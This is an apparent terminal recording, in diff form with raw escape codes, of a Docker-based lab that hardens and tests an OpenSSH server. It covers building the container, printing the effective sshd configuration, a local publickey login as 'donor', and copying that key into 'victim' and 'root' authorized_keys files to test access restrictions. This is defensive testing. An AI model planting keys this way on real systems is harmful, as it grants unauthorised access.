+        chown root:root /etc/ssh/authorized_keys /etc/ssh/authorized_keys/donor
+        chmod 755 /etc/ssh/authorized_keys
+        chmod 644 /etc/ssh/authorized_keys/donor
+
+        if [ ! -f /etc/ssh/hardened_host_ed25519_key ]; then
+          ssh-keygen -q -t ed25519 -N '' -f /etc/ssh/hardened_host_ed25519_key
+        fi
+
+        /usr/sbin/sshd -t -f /run/lab-hardening/sshd_config
+        exec /usr/sbin/sshd -D -e -f /run/lab-hardening/sshd_config
+
+networks:
+  hardened_labnet:
+    internal: true[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis !? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:19 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hdocker --context lima-sshole-x86 compose \
+  -f docker-compose.hardened.yml config --quiet[K[A[45D[32md[32mo[32mc[32mk[32me[32mr[39m[1B[4md[4mo[4mc[4mk[4me[4mr[4m-[4mc[4mo[4mm[4mp[4mo[4ms[4me[4m.[4mh[4ma[4mr[4md[4me[4mn[4me[4md[4m.[4my[4mm[4ml[24m[15C[?2004l
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis !? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:20 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hdocker --context lima-sshole-x86 compose \
+  -f docker-compose.hardened.yml up -d[K[A[36D[32md[32mo[32mc[32mk[32me[32mr[39m[1B[4md[4mo[4mc[4mk[4me[4mr[4m-[4mc[4mo[4mm[4mp[4mo[4ms[4me[4m.[4mh[4ma[4mr[4md[4me[4mn[4me[4md[4m.[4my[4mm[4ml[24m[6C[?2004l
+[?25l[0G[+] up 0/1
+ [33m⠋[0m Network sshole-hardening_hardened_labnet Creating                                                                                                                          [34m0.0s[0m
+[?25h[?25l[2A[0G[+] up 0/1
+ [33m⠙[0m Network sshole-hardening_hardened_labnet Creating                                                                                                                          [34m0.1s[0m
+[?25h[?25l[2A[0G[+] up 0/1
+ [33m⠹[0m Network sshole-hardening_hardened_labnet Creating                                                                                                                          [34m0.2s[0m
+[?25h[?25l[2A[0G[+] up 0/1
+ [33m⠸[0m Network sshole-hardening_hardened_labnet Creating                                                                                                                          [34m0.3s[0m
+[?25h[?25l[2A[0G[+] up 0/1
+ [33m⠼[0m Network sshole-hardening_hardened_labnet Creating                                                                                                                          [34m0.4s[0m
+[?25h[?25l[2A[0G[+] up 1/2
+ [32m✔[0m Network sshole-hardening_hardened_labnet [32mCreated[0m                                                                                                                           [34m0.5s[0m
+ [33m⠋[0m Container sshole-hardened                Creating                                                                                                                          [34m0.1s[0m
+[?25h[?25l[3A[0G[+] up 1/2
+ [32m✔[0m Network sshole-hardening_hardened_labnet [32mCreated[0m                                                                                                                           [34m0.5s[0m
+ [33m⠙[0m Container sshole-hardened                Creating                                                                                                                          [34m0.2s[0m
+[?25h[?25l[3A[0G[+] up 1/2
+ [32m✔[0m Network sshole-hardening_hardened_labnet [32mCreated[0m                                                                                                                           [34m0.5s[0m
+ [33m⠹[0m Container sshole-hardened                Creating                                                                                                                          [34m0.3s[0m
+[?25h[?25l[3A[0G[+] up 2/2
+ [32m✔[0m Network sshole-hardening_hardened_labnet [32mCreated[0m                                                                                                                           [34m0.5s[0m
+ [32m✔[0m Container sshole-hardened                [32mCreated[0m                                                                                                                           [34m0.3s[0m
+[?25h[?25l[3A[0G[+] up 1/2
+ [32m✔[0m Network sshole-hardening_hardened_labnet [32mCreated[0m                                                                                                                           [34m0.5s[0m
+ [33m⠸[0m Container sshole-hardened                Starting                                                                                                                          [34m0.5s[0m
+[?25h[?25l[3A[0G[+] up 1/2
+ [32m✔[0m Network sshole-hardening_hardened_labnet [32mCreated[0m                                                                                                                           [34m0.5s[0m
+ [33m⠼[0m Container sshole-hardened                Starting                                                                                                                          [34m0.6s[0m
+[?25h[?25l[3A[0G[+] up 1/2
+ [32m✔[0m Network sshole-hardening_hardened_labnet [32mCreated[0m                                                                                                                           [34m0.5s[0m
+ [33m⠴[0m Container sshole-hardened                Starting                                                                                                                          [34m0.7s[0m
+[?25h[?25l[3A[0G[+] up 1/2
+ [32m✔[0m Network sshole-hardening_hardened_labnet [32mCreated[0m                                                                                                                           [34m0.5s[0m
+ [33m⠦[0m Container sshole-hardened                Starting                                                                                                                          [34m0.8s[0m
+[?25h[?25l[3A[0G[+] up 1/2
+ [32m✔[0m Network sshole-hardening_hardened_labnet [32mCreated[0m                                                                                                                           [34m0.5s[0m
+ [33m⠧[0m Container sshole-hardened                Starting                                                                                                                          [34m0.9s[0m
+[?25h[?25l[3A[0G[+] up 1/2
+ [32m✔[0m Network sshole-hardening_hardened_labnet [32mCreated[0m                                                                                                                           [34m0.5s[0m
+ [33m⠇[0m Container sshole-hardened                Starting                                                                                                                          [34m1.0s[0m
+[?25h[?25l[3A[0G[+] up 1/2
+ [32m✔[0m Network sshole-hardening_hardened_labnet [32mCreated[0m                                                                                                                           [34m0.5s[0m
+ [33m⠏[0m Container sshole-hardened                Starting                                                                                                                          [34m1.1s[0m
+[?25h[?25l[3A[0G[+] up 1/2
+ [32m✔[0m Network sshole-hardening_hardened_labnet [32mCreated[0m                                                                                                                           [34m0.5s[0m
+ [33m⠋[0m Container sshole-hardened                Starting                                                                                                                          [34m1.2s[0m
+[?25h[?25l[3A[0G[+] up 1/2
+ [32m✔[0m Network sshole-hardening_hardened_labnet [32mCreated[0m                                                                                                                           [34m0.5s[0m
+ [33m⠙[0m Container sshole-hardened                Starting                                                                                                                          [34m1.3s[0m
+[?25h[?25l[3A[0G[+] up 1/2
+ [32m✔[0m Network sshole-hardening_hardened_labnet [32mCreated[0m                                                                                                                           [34m0.5s[0m
+ [33m⠹[0m Container sshole-hardened                Starting                                                                                                                          [34m1.4s[0m
+[?25h[?25l[3A[0G[+] up 1/2
+ [32m✔[0m Network sshole-hardening_hardened_labnet [32mCreated[0m                                                                                                                           [34m0.5s[0m
+ [33m⠸[0m Container sshole-hardened                Starting                                                                                                                          [34m1.5s[0m
+[?25h[?25l[3A[0G[+] up 1/2
+ [32m✔[0m Network sshole-hardening_hardened_labnet [32mCreated[0m                                                                                                                           [34m0.5s[0m
+ [33m⠼[0m Container sshole-hardened                Starting                                                                                                                          [34m1.6s[0m
+[?25h[?25l[3A[0G[+] up 1/2
+ [32m✔[0m Network sshole-hardening_hardened_labnet [32mCreated[0m                                                                                                                           [34m0.5s[0m
+ [33m⠴[0m Container sshole-hardened                Starting                                                                                                                          [34m1.7s[0m
+[?25h[?25l[3A[0G[+] up 1/2
+ [32m✔[0m Network sshole-hardening_hardened_labnet [32mCreated[0m                                                                                                                           [34m0.5s[0m
+ [33m⠦[0m Container sshole-hardened                Starting                                                                                                                          [34m1.8s[0m
+[?25h[?25l[3A[0G[+] up 2/2
+ [32m✔[0m Network sshole-hardening_hardened_labnet [32mCreated[0m                                                                                                                           [34m0.5s[0m
+ [32m✔[0m Container sshole-hardened                [32mStarted[0m                                                                                                                           [34m1.9s[0m
+[?25h[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis !? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:20 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004h
+docker --context lima-sshole-x86 compose \[K
+  -f docker-compose.hardened.yml ps -a[K[A[32md[32mo[32mc[32mk[32me[32mr[39m[1B[4md[4mo[4mc[4mk[4me[4mr[4m-[4mc[4mo[4mm[4mp[4mo[4ms[4me[4m.[4mh[4ma[4mr[4md[4me[4mn[4me[4md[4m.[4my[4mm[4ml[24m[6C[?2004l
+NAME              IMAGE                                   COMMAND                  SERVICE    CREATED         STATUS         PORTS
+sshole-hardened   sshole-patched:security-analysis-base   "/bin/sh -ec 'mkdir …"   hardened   6 seconds ago   Up 5 seconds   22/tcp
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis !? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:20 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hdocker --context lima-sshole-x86 compose \
+  -f docker-compose.hardened.yml logs --no-color --tail=30[K[A[56D[32md[32mo[32mc[32mk[32me[32mr[39m[1B[4md[4mo[4mc[4mk[4me[4mr[4m-[4mc[4mo[4mm[4mp[4mo[4ms[4me[4m.[4mh[4ma[4mr[4md[4me[4mn[4me[4md[4m.[4my[4mm[4ml[24m[26C[?2004l
+sshole-hardened  | Server listening on 0.0.0.0 port 22.
+sshole-hardened  | Server listening on :: port 22.
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis !? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:20 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hdocker --context lima-sshole-x86 inspect \
+  sshole-patched sshole-hardened \[K
+  --format '{{.Name}} {{.Image}}'[K[A[A[31D[32md[32mo[32mc[32mk[32me[32mr[39m[2B[3C[33m'[33m{[33m{[33m.[33mN[33ma[33mm[33me[33m}[33m}[33m [33m{[33m{[33m.[33mI[33mm[33ma[33mg[33me[33m}[33m}[33m'[39m[?2004l
+/sshole-patched sha256:999bae350eba7ce8beb4dc45b5d9dcf2ec6409f4aa742d4afc47e359a4f24729
+/sshole-hardened sha256:999bae350eba7ce8beb4dc45b5d9dcf2ec6409f4aa742d4afc47e359a4f24729
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis !? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:20 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hdocker --context lima-sshole-x86 compose \
+  -f docker-compose.hardened.yml up -d hardened[K[A[45D[32md[32mo[32mc[32mk[32me[32mr[39m[1B[4md[4mo[4mc[4mk[4me[4mr[4m-[4mc[4mo[4mm[4mp[4mo[4ms[4me[4m.[4mh[4ma[4mr[4md[4me[4mn[4me[4md[4m.[4my[4mm[4ml[24m[15C[?2004l
+[?25l[0G[+] up 0/1
+ [33m⠋[0m Container sshole-hardened Recreate                                                                                                                                         [34m0.0s[0m
+[?25h[?25l[2A[0G[+] up 0/1
+ [33m⠙[0m Container sshole-hardened Recreate                                                                                                                                         [34m0.1s[0m
+[?25h[?25l[2A[0G[+] up 0/1
+ [33m⠹[0m Container sshole-hardened Recreate                                                                                                                                         [34m0.2s[0m
+[?25h[?25l[2A[0G[+] up 0/1
+ [33m⠸[0m Container sshole-hardened Recreate                                                                                                                                         [34m0.3s[0m
+[?25h[?25l[2A[0G[+] up 0/1
+ [33m⠼[0m Container sshole-hardened Recreate                                                                                                                                         [34m0.4s[0m
+[?25h[?25l[2A[0G[+] up 0/1
+ [33m⠴[0m Container sshole-hardened Recreate                                                                                                                                         [34m0.5s[0m
+[?25h[?25l[2A[0G[+] up 0/1
+ [33m⠦[0m Container sshole-hardened Recreate                                                                                                                                         [34m0.6s[0m
+[?25h[?25l[2A[0G[+] up 0/1
+ [33m⠧[0m Container sshole-hardened Recreate                                                                                                                                         [34m0.7s[0m
+[?25h[?25l[2A[0G[+] up 0/1
+ [33m⠇[0m Container sshole-hardened Recreate                                                                                                                                         [34m0.8s[0m
+[?25h[?25l[2A[0G[+] up 0/1
+ [33m⠏[0m Container sshole-hardened Recreate                                                                                                                                         [34m0.9s[0m
+[?25h[?25l[2A[0G[+] up 0/1
+ [33m⠋[0m Container sshole-hardened Recreate                                                                                                                                         [34m1.0s[0m
+[?25h[?25l[2A[0G[+] up 0/1
+ [33m⠙[0m Container sshole-hardened Recreate                                                                                                                                         [34m1.1s[0m
+[?25h[?25l[2A[0G[+] up 0/1
+ [33m⠹[0m Container sshole-hardened Recreate                                                                                                                                         [34m1.2s[0m
+[?25h[?25l[2A[0G[+] up 1/1
+ [32m✔[0m Container sshole-hardened [32mRecreated[0m                                                                                                                                        [34m1.3s[0m
+[?25h[?25l[2A[0G[+] up 0/1
+ [33m⠸[0m Container sshole-hardened Starting                                                                                                                                         [34m1.4s[0m
+[?25h[?25l[2A[0G[+] up 0/1
+ [33m⠼[0m Container sshole-hardened Starting                                                                                                                                         [34m1.5s[0m
+[?25h[?25l[2A[0G[+] up 0/1
+ [33m⠴[0m Container sshole-hardened Starting                                                                                                                                         [34m1.6s[0m
+[?25h[?25l[2A[0G[+] up 0/1
+ [33m⠦[0m Container sshole-hardened Starting                                                                                                                                         [34m1.7s[0m
+[?25h[?25l[2A[0G[+] up 0/1
+ [33m⠧[0m Container sshole-hardened Starting                                                                                                                                         [34m1.8s[0m
+[?25h[?25l[2A[0G[+] up 0/1
+ [33m⠇[0m Container sshole-hardened Starting                                                                                                                                         [34m1.9s[0m
+[?25h[?25l[2A[0G[+] up 0/1
+ [33m⠏[0m Container sshole-hardened Starting                                                                                                                                         [34m2.0s[0m
+[?25h[?25l[2A[0G[+] up 0/1
+ [33m⠋[0m Container sshole-hardened Starting                                                                                                                                         [34m2.1s[0m
+[?25h[?25l[2A[0G[+] up 0/1
+ [33m⠙[0m Container sshole-hardened Starting                                                                                                                                         [34m2.2s[0m
+[?25h[?25l[2A[0G[+] up 0/1
+ [33m⠹[0m Container sshole-hardened Starting                                                                                                                                         [34m2.3s[0m
+[?25h[?25l[2A[0G[+] up 0/1
+ [33m⠸[0m Container sshole-hardened Starting                                                                                                                                         [34m2.4s[0m
+[?25h[?25l[2A[0G[+] up 0/1
+ [33m⠼[0m Container sshole-hardened Starting                                                                                                                                         [34m2.5s[0m
+[?25h[?25l[2A[0G[+] up 1/1
+ [32m✔[0m Container sshole-hardened [32mStarted[0m                                                                                                                                          [34m2.6s[0m
+[?25h[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis !? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:27 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hdocker --context lima-sshole-x86 compose \
+  -f docker-compose.hardened.yml exec hardened sh[K[A[47D[32md[32mo[32mc[32mk[32me[32mr[39m[1B[4md[4mo[4mc[4mk[4me[4mr[4m-[4mc[4mo[4mm[4mp[4mo[4ms[4me[4m.[4mh[4ma[4mr[4md[4me[4mn[4me[4md[4m.[4my[4mm[4ml[24m[17C[?2004l
+/ # [6n/usr/sbin/sshd -t -f /run/lab-hardening/sshd_config
+/ # [6necho "Configuration validation exit code: $?"
+Configuration validation exit code: 0
+/ # [6n/usr/sbin/sshd -T -f /run/lab-hardening/sshd_config
+port 22
+addressfamily any
+listenaddress [::]:22
+listenaddress 0.0.0.0:22
+logingracetime 30
+x11displayoffset 10
+maxauthtries 3
+maxsessions 2
+clientaliveinterval 0
+clientalivecountmax 3
+requiredrsasize 1024
+streamlocalbindmask 0177
+unusedconnectiontimeout none
+permitrootlogin no
+ignorerhosts yes
+ignoreuserknownhosts no
+hostbasedauthentication no
+hostbasedusesnamefrompacketonly no
+pubkeyauthentication yes
+passwordauthentication no
+kbdinteractiveauthentication no
+printmotd yes
+x11forwarding no
+x11uselocalhost yes
+permittty yes
+permituserrc no
+strictmodes yes
+tcpkeepalive yes
+permitemptypasswords no
+compression yes
+gatewayports no
+usedns no
+allowtcpforwarding no
+allowagentforwarding no
+disableforwarding yes
+allowstreamlocalforwarding no
+streamlocalbindunlink no
+fingerprinthash SHA256
+exposeauthinfo no
+refuseconnection no
+pidfile /run/sshd.pid
+modulifile /etc/ssh/moduli
+xauthlocation /usr/bin/xauth
+ciphers chacha20-poly1305@openssh.com,aes128-gcm@openssh.com,aes256-gcm@openssh.com,aes128-ctr,aes192-ctr,aes256-ctr
+macs umac-64-etm@openssh.com,umac-128-etm@openssh.com,hmac-sha2-256-etm@openssh.com,hmac-sha2-512-etm@openssh.com,hmac-sha1-etm@openssh.com,umac-64@openssh.com,umac-128@openssh.com,hmac-sha2-256,hmac-sha2-512,hmac-sha1
+banner none
+forcecommand none
+chrootdirectory none
+trustedusercakeys none
+revokedkeys none
+securitykeyprovider internal
+authorizedprincipalsfile none
+versionaddendum none
+authorizedkeyscommand none
+authorizedkeyscommanduser none
+authorizedprincipalscommand none
+authorizedprincipalscommanduser none
+hostkeyagent none
+kexalgorithms mlkem768x25519-sha256,sntrup761x25519-sha512,sntrup761x25519-sha512@openssh.com,curve25519-sha256,curve25519-sha256@libssh.org,ecdh-sha2-nistp256,ecdh-sha2-nistp384,ecdh-sha2-nistp521
+casignaturealgorithms ssh-ed25519,ecdsa-sha2-nistp256,ecdsa-sha2-nistp384,ecdsa-sha2-nistp521,sk-ssh-ed25519@openssh.com,sk-ecdsa-sha2-nistp256@openssh.com,rsa-sha2-512,rsa-sha2-256
+hostbasedacceptedalgorithms ssh-ed25519-cert-v01@openssh.com,ecdsa-sha2-nistp256-cert-v01@openssh.com,ecdsa-sha2-nistp384-cert-v01@openssh.com,ecdsa-sha2-nistp521-cert-v01@openssh.com,sk-ssh-ed25519-cert-v01@openssh.com,sk-ecdsa-sha2-nistp256-cert-v01@openssh.com,rsa-sha2-512-cert-v01@openssh.com,rsa-sha2-256-cert-v01@openssh.com,ssh-ed25519,ecdsa-sha2-nistp256,ecdsa-sha2-nistp384,ecdsa-sha2-nistp521,sk-ssh-ed25519@openssh.com,sk-ecdsa-sha2-nistp256@openssh.com,rsa-sha2-512,rsa-sha2-256
+hostkeyalgorithms ssh-ed25519-cert-v01@openssh.com,ecdsa-sha2-nistp256-cert-v01@openssh.com,ecdsa-sha2-nistp384-cert-v01@openssh.com,ecdsa-sha2-nistp521-cert-v01@openssh.com,sk-ssh-ed25519-cert-v01@openssh.com,sk-ecdsa-sha2-nistp256-cert-v01@openssh.com,rsa-sha2-512-cert-v01@openssh.com,rsa-sha2-256-cert-v01@openssh.com,ssh-ed25519,ecdsa-sha2-nistp256,ecdsa-sha2-nistp384,ecdsa-sha2-nistp521,sk-ssh-ed25519@openssh.com,sk-ecdsa-sha2-nistp256@openssh.com,rsa-sha2-512,rsa-sha2-256
+pubkeyacceptedalgorithms ssh-ed25519-cert-v01@openssh.com,ecdsa-sha2-nistp256-cert-v01@openssh.com,ecdsa-sha2-nistp384-cert-v01@openssh.com,ecdsa-sha2-nistp521-cert-v01@openssh.com,sk-ssh-ed25519-cert-v01@openssh.com,sk-ecdsa-sha2-nistp256-cert-v01@openssh.com,rsa-sha2-512-cert-v01@openssh.com,rsa-sha2-256-cert-v01@openssh.com,ssh-ed25519,ecdsa-sha2-nistp256,ecdsa-sha2-nistp384,ecdsa-sha2-nistp521,sk-ssh-ed25519@openssh.com,sk-ecdsa-sha2-nistp256@openssh.com,rsa-sha2-512,rsa-sha2-256
+sshdsessionpath /usr/lib/ssh/sshd-session
+sshdauthpath /usr/lib/ssh/sshd-auth
+persourcepenaltyexemptlist none
+loglevel VERBOSE
+syslogfacility AUTH
+authorizedkeysfile /etc/ssh/authorized_keys/%u
+hostkey /etc/ssh/hardened_host_ed25519_key
+allowusers donor
+authenticationmethods publickey
+channeltimeout none
+subsystem sftp internal-sftp
+maxstartups 5:30:10
+persourcemaxstartups none
+persourcenetblocksize 32:128
+permittunnel no
+ipqos af21 cs1
+rekeylimit 0 0
+permitopen any
+permitlisten any
+permituserenvironment no
+pubkeyauthoptions none
+persourcepenalties crash:90 authfail:5 noauth:1 grace-exceeded:10 refuseconnection:10 max:600 min:15 max-sources4:65536 max-sources6:65536 overflow:permissive overflow6:permissive
+/ # [6nssh-keygen -lf /etc/ssh/hardened_host_ed25519_key.pub
+256 SHA256:Qgb11HQad2Nj7eoGn9OfH686r/TN1lGH8m+PTYn8XiE root@ac729d802fc9 (ED25519)
+/ # [6nexit
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis !? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:27 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hdocker --context lima-sshole-x86 run -d \
+  --name sshole-security-client \[K
+  --pull=never \[K
+  --network container:sshole-hardened \[K
+  --security-opt no-new-privileges:true \[K
+  --entrypoint /bin/sh \[K
+  sshole-patched:security-analysis-base \[K
+  -c 'tail -f /dev/null'[K[7A[22D[32md[32mo[32mc[32mk[32me[32mr[39m[5B[7C[4m/[4mb[4mi[4mn[4m/[4ms[4mh[24m[2B[17D[33m'[33mt[33ma[33mi[33ml[33m [33m-[33mf[33m [33m/[33md[33me[33mv[33m/[33mn[33mu[33ml[33ml[33m'[39m[?2004l
+464b6fcdfc65e4f0c3e3089e5ab6901c7b8fa38d1495df163432b7e2dd2cfe33
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis !? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:28 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hdocker --context lima-sshole-x86 cp \
+  .lab-keys/donor_ed25519 \[K
+  sshole-security-client:/tmp/donor_ed25519[K[A[A[41D[32md[32mo[32mc[32mk[32me[32mr[39m[1B[4m.[4ml[4ma[4mb[4m-[4mk[4me[4my[4ms[4m/[4md[4mo[4mn[4mo[4mr[4m_[4me[4md[4m2[4m5[4m5[4m1[4m9[24m[1B[18C[?2004l
+Successfully copied 2.05kB to sshole-security-client:/tmp/donor_ed25519
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis !? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:28 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hdocker --context lima-sshole-x86 exec -it sshole-security-client sh[67D[32md[32mo[32mc[32mk[32me[32mr[39m[61C[?2004l
+/ # [6nchmod 600 /tmp/donor_ed25519
+/ # [6nssh -F /dev/null \
+>   -i /tmp/donor_ed25519 \
+>   -o IdentitiesOnly=yes \
+>   -o IdentityAgent=none \
+>   -o PreferredAuthentications=publickey \
+>   -o HostKeyAlgorithms=ssh-ed25519 \
+>   -o UserKnownHostsFile=/tmp/known_hosts \
+>   -o ConnectTimeout=15 \
+>   -p 22 donor@127.0.0.1 id
+The authenticity of host '127.0.0.1 (127.0.0.1)' can't be established.
+ED25519 key fingerprint is SHA256:Qgb11HQad2Nj7eoGn9OfH686r/TN1lGH8m+PTYn8XiE.
+This key is not known by any other names.
+Are you sure you want to continue connecting (yes/no/[fingerprint])? yes
+Warning: Permanently added '127.0.0.1' (ED25519) to the list of known hosts.
+uid=1000(donor) gid=1000(donor) groups=1000(donor)
+/ # [6necho "SSH exit code: $?"
+SSH exit code: 0
+/ # [6nexit
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis !? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:30 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hdocker --context lima-sshole-x86 compose \
+  -f docker-compose.hardened.yml logs \[K
+  --no-color --timestamps --tail=30 hardened[K[A[A[42D[32md[32mo[32mc[32mk[32me[32mr[39m[1B[4md[4mo[4mc[4mk[4me[4mr[4m-[4mc[4mo[4mm[4mp[4mo[4ms[4me[4m.[4mh[4ma[4mr[4md[4me[4mn[4me[4md[4m.[4my[4mm[4ml[24m[1B[12C[?2004l
+sshole-hardened  | 2026-12-15T23:27:09.671477009Z Server listening on 0.0.0.0 port 22.
+sshole-hardened  | 2026-12-15T23:27:09.673078001Z Server listening on :: port 22.
+sshole-hardened  | 2026-12-15T23:29:28.628626529Z Connection from 127.0.0.1 port 52606 on 127.0.0.1 port 22 rdomain ""
+sshole-hardened  | 2026-12-15T23:29:31.340466444Z Accepted key ED25519 SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww found at /etc/ssh/authorized_keys/donor:1
+sshole-hardened  | 2026-12-15T23:29:31.355842370Z Postponed publickey for donor from 127.0.0.1 port 52606 ssh2 [preauth]
+sshole-hardened  | 2026-12-15T23:29:31.361153344Z Accepted key ED25519 SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww found at /etc/ssh/authorized_keys/donor:1
+sshole-hardened  | 2026-12-15T23:29:31.387535217Z Accepted publickey for donor from 127.0.0.1 port 52606 ssh2: ED25519 SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww
+sshole-hardened  | 2026-12-15T23:29:31.415194084Z User child is on pid 27
+sshole-hardened  | 2026-12-15T23:29:31.465689839Z Starting session: command for donor from 127.0.0.1 port 52606 id 0
+sshole-hardened  | 2026-12-15T23:29:31.493657705Z Close session: user donor from 127.0.0.1 port 52606 id 0
+sshole-hardened  | 2026-12-15T23:29:31.496931689Z Received disconnect from 127.0.0.1 port 52606:11: disconnected by user
+sshole-hardened  | 2026-12-15T23:29:31.497117688Z Disconnected from user donor 127.0.0.1 port 52606
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis !? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:30 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hdocker --context lima-sshole-x86 compose \
+  -f docker-compose.hardened.yml exec hardened sh[K[A[47D[32md[32mo[32mc[32mk[32me[32mr[39m[1B[4md[4mo[4mc[4mk[4me[4mr[4m-[4mc[4mo[4mm[4mp[4mo[4ms[4me[4m.[4mh[4ma[4mr[4md[4me[4mn[4me[4md[4m.[4my[4mm[4ml[24m[17C[?2004l
+/ # [6ncp /etc/ssh/authorized_keys/donor /etc/ssh/authorized_keys/victim
+/ # [6ncp /etc/ssh/authorized_keys/donor /etc/ssh/authorized_keys/root
+/ # [6nchmod 644 /etc/ssh/authorized_keys/victim /etc/ssh/authorized_keys/root
+/ # [6nssh-keygen -lf /etc/ssh/authorized_keys/victim
+256 SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww sshole-lab-donor (ED25519)
+/ # [6nssh-keygen -lf /etc/ssh/authorized_keys/root
+256 SHA256:K637fAqT//C7Cq5TGQGlW8l2nTmbx+O1FztZiXt9Iww sshole-lab-donor (ED25519)
+/ # [6nexit
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis !? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:34 [0m[38;2;29;34;48m [0m
